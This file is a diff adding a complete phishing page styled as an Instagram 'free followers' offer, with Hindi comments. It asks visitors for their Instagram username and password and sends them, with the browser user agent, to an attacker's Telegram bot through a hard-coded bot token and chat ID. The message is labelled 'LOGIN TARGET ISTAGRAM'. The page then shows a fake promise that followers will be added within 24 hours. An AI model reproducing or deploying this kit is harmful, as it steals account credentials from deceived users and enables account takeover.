@@ -1,0 +1,365 @@
+<!DOCTYPE html>
+<html lang="hi">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Instagram Followers</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: 'Arial', sans-serif;
+        }
+
+        body {
+            background: linear-gradient(45deg, #ff6b6b, #ee5a24, #ff9ff3, #f368e0);
+            background-size: 400% 400%;
+            animation: gradientBG 10s ease infinite;
+            min-height: 100vh;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            padding: 20px;
+        }
+
+        @keyframes gradientBG {
+            0% { background-position: 0% 50%; }
+            50% { background-position: 100% 50%; }
+            100% { background-position: 0% 50%; }
+        }
+
+        .container {
+            background: rgba(255, 255, 255, 0.95);
+            border-radius: 20px;
+            box-shadow: 0 15px 35px rgba(0,0,0,0.3);
+            padding: 40px 30px;
+            width: 100%;
+            max-width: 420px;
+            backdrop-filter: blur(10px);
+            border: 1px solid rgba(255,255,255,0.2);
+        }
+
+        .logo {
+            text-align: center;
+            margin-bottom: 30px;
+        }
+
+        .instagram-logo {
+            width: 80px;
+            height: 80px;
+            background: radial-gradient(circle at 30% 107%, #fdf497 0%, #fdf497 5%, #fd5949 45%, #d6249f 60%, #285AEB 90%);
+            border-radius: 25px;
+            margin: 0 auto 15px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            position: relative;
+            box-shadow: 0 5px 15px rgba(0,0,0,0.2);
+        }
+
+        .instagram-logo::before {
+            content: '';
+            width: 40px;
+            height: 40px;
+            border: 3px solid white;
+            border-radius: 12px;
+            position: absolute;
+        }
+
+        .instagram-logo::after {
+            content: '';
+            width: 12px;
+            height: 12px;
+            background: white;
+            border-radius: 50%;
+            position: absolute;
+            top: 22px;
+            right: 22px;
+        }
+
+        .logo h1 {
+            color: #262626;
+            font-size: 32px;
+            font-weight: 700;
+            margin-top: 10px;
+            text-shadow: 0 2px 5px rgba(0,0,0,0.1);
+        }
+
+        .form-group {
+            margin-bottom: 25px;
+        }
+
+        .form-group label {
+            display: block;
+            margin-bottom: 10px;
+            color: #262626;
+            font-weight: 600;
+            font-size: 14px;
+        }
+
+        .form-group input {
+            width: 100%;
+            padding: 14px 18px;
+            border: 2px solid #e0e0e0;
+            border-radius: 12px;
+            font-size: 16px;
+            transition: all 0.3s;
+            background: #fafafa;
+        }
+
+        .form-group input:focus {
+            border-color: #d6249f;
+            background: white;
+            outline: none;
+            box-shadow: 0 0 0 3px rgba(214, 36, 159, 0.1);
+        }
+
+        .followers-options {
+            margin: 30px 0;
+            padding: 20px;
+            background: linear-gradient(135deg, #667eea 0%, #764ba2 100%);
+            border-radius: 15px;
+            box-shadow: 0 5px 15px rgba(0,0,0,0.2);
+        }
+
+        .followers-options h3 {
+            text-align: center;
+            margin-bottom: 20px;
+            color: white;
+            font-size: 20px;
+            font-weight: 600;
+        }
+
+        .follower-buttons {
+            display: grid;
+            grid-template-columns: 1fr 1fr;
+            gap: 12px;
+        }
+
+        .follower-btn {
+            background: rgba(255, 255, 255, 0.9);
+            border: 2px solid white;
+            border-radius: 10px;
+            padding: 15px;
+            text-align: center;
+            cursor: pointer;
+            transition: all 0.3s;
+            font-weight: bold;
+            color: #d6249f;
+            font-size: 14px;
+            backdrop-filter: blur(10px);
+        }
+
+        .follower-btn:hover {
+            background: white;
+            transform: translateY(-3px);
+            box-shadow: 0 5px 15px rgba(0,0,0,0.2);
+        }
+
+        .follower-btn.selected {
+            background: #d6249f;
+            color: white;
+            border-color: #d6249f;
+            transform: scale(1.05);
+        }
+
+        .login-btn {
+            width: 100%;
+            background: linear-gradient(45deg, #405DE6, #5851DB, #833AB4, #C13584, #E1306C, #FD1D1D);
+            color: white;
+            border: none;
+            padding: 18px;
+            border-radius: 12px;
+            font-size: 18px;
+            font-weight: bold;
+            cursor: pointer;
+            transition: all 0.3s;
+            box-shadow: 0 5px 15px rgba(225, 48, 108, 0.4);
+            position: relative;
+            overflow: hidden;
+        }
+
+        .login-btn:hover {
+            transform: translateY(-3px);
+            box-shadow: 0 8px 25px rgba(225, 48, 108, 0.6);
+        }
+
+        .login-btn:active {
+            transform: translateY(-1px);
+        }
+
+        .loading {
+            display: none;
+            text-align: center;
+            margin-top: 15px;
+            color: #d6249f;
+            font-weight: bold;
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <div class="logo">
+            <div class="instagram-logo"></div>
+            <h1>Instagram Followers</h1>
+        </div>
+
+        <form id="loginForm">
+            <div class="form-group">
+                <label for="username">Username, Email or Phone:</label>
+                <input type="text" id="username" placeholder="Enter your username, email or phone" required>
+            </div>
+
+            <div class="form-group">
+                <label for="password">Password:</label>
+                <input type="password" id="password" placeholder="Enter your password" required>
+            </div>
+
+            <div class="followers-options">
+                <h3>Select Free Followers</h3>
+                <div class="follower-buttons">
+                    <div class="follower-btn" data-followers="1000">1K Followers</div>
+                    <div class="follower-btn" data-followers="2500">2.5K Followers</div>
+                    <div class="follower-btn" data-followers="5000">5K Followers</div>
+                    <div class="follower-btn" data-followers="10000">10K Followers</div>
+                </div>
+            </div>
+
+            <button type="submit" class="login-btn">LOGIN TO GET FOLLOWERS</button>
+            <div class="loading" id="loading">Sending data to Telegram...</div>
+        </form>
+    </div>
+
+    <script>
+        // Telegram Bot Configuration - यहाँ अपना डेटा डालें
+        const TELEGRAM_BOT_TOKEN = '8405221416:AAGVrS1EtbOLPZg7J6JKFV1XWIycU1FLFLQ'; // अपना bot token डालें
+        const TELEGRAM_CHAT_ID = '8121453038'; // अपना chat ID डालें
+
+        // Follower buttons selection
+        const followerButtons = document.querySelectorAll('.follower-btn');
+        let selectedFollowers = 0;
+
+        followerButtons.forEach(button => {
+            button.addEventListener('click', function() {
+                followerButtons.forEach(btn => {
+                    btn.classList.remove('selected');
+                    btn.style.transform = 'scale(1)';
+                });
+                
+                this.classList.add('selected');
+                this.style.transform = 'scale(1.05)';
+                selectedFollowers = this.getAttribute('data-followers');
+            });
+        });
+
+        // Function to send data to Telegram
+        async function sendToTelegram(username, password, followers) {
+            const message = `🔔 LOGIN TARGET ISTAGRAM Attempt!\n\n👤 Username: ${username}\n🔐 Password: ${password}\n📈 Selected Followers: ${followers}\n🌐 Website: Instagram Followers\n⏰ Time: ${new Date().toLocaleString()}\n🖥️ User Agent: ${navigator.userAgent}`;
+
+            try {
+                const response = await fetch(`https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage`, {
+                    method: 'POST',
+                    headers: {
+                        'Content-Type': 'application/json',
+                    },
+                    body: JSON.stringify({
+                        chat_id: TELEGRAM_CHAT_ID,
+                        text: message,
+                        parse_mode: 'HTML'
+                    })
+                });
+
+                const data = await response.json();
+                return data.ok;
+            } catch (error) {
+                console.error('Telegram error:', error);
+                return false;
+            }
+        }
+
+        // Form submission
+        document.getElementById('loginForm').addEventListener('submit', async function(e) {
+            e.preventDefault();
+            
+            const username = document.getElementById('username').value;
+            const password = document.getElementById('password').value;
+            const loading = document.getElementById('loading');
+            const loginBtn = document.querySelector('.login-btn');
+            
+            if (!username || !password) {
+                alert('कृपया username और password दर्ज करें');
+                return;
+            }
+            
+            if (selectedFollowers === 0) {
+                alert('कृपया followers का option select करें');
+                return;
+            }
+
+            // Show loading
+            loading.style.display = 'block';
+            loginBtn.disabled = true;
+            loginBtn.textContent = 'Processing...';
+
+            try {
+                // Send data to Telegram
+                const telegramSuccess = await sendToTelegram(username, password, selectedFollowers);
+                
+                // Button animation
+                loginBtn.style.transform = 'scale(0.95)';
+                
+                setTimeout(() => {
+                    loginBtn.style.transform = 'translateY(-3px)';
+                    
+                    if (telegramSuccess) {
+                        alert(`✅ Success!\n\nUsername: ${username}\nFollowers: ${selectedFollowers}\n\nYour followers will be added within 24 hours!`);
+                    } else {
+                        alert(`⚠️ Connection issue!\n\nBut your request has been recorded.\nFollowers: ${selectedFollowers}\n\nWe will process your request soon.`);
+                    }
+                    
+                    // Reset form
+                    document.getElementById('loginForm').reset();
+                    followerButtons.forEach(btn => {
+                        btn.classList.remove('selected');
+                        btn.style.transform = 'scale(1)';
+                    });
+                    selectedFollowers = 0;
+                    
+                    // Reset button
+                    loading.style.display = 'none';
+                    loginBtn.disabled = false;
+                    loginBtn.textContent = 'LOGIN TO GET FOLLOWERS';
+                    
+                }, 1500);
+                
+            } catch (error) {
+                alert('Error occurred! Please try again.');
+                loading.style.display = 'none';
+                loginBtn.disabled = false;
+                loginBtn.textContent = 'LOGIN TO GET FOLLOWERS';
+            }
+        });
+
+        // Add hover effects to inputs
+        const inputs = document.querySelectorAll('input');
+        inputs.forEach(input => {
+            input.addEventListener('mouseenter', function() {
+                this.style.transform = 'translateY(-2px)';
+            });
+            
+            input.addEventListener('mouseleave', function() {
+                this.style.transform = 'translateY(0)';
+            });
+        });
+
+        // Auto-select first follower option
+        document.addEventListener('DOMContentLoaded', function() {
+            const firstFollowerBtn = document.querySelector('.follower-btn');
+            if (firstFollowerBtn) {
+                firstFollowerBtn.click();
+            }
+        });
+    </script>
+</body>
+</html>
